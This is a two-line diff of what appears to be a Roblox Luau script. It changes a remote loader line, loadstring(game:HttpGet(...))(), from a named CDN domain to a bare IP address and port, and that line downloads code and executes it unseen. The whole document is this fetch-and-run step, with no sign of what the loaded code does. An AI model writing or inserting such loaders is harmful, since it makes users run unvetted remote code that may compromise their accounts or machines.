@@ -1,2 +1,2 @@
 ID="d395199b-aaae-4c74-a456-467f47e3a86c";
-loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
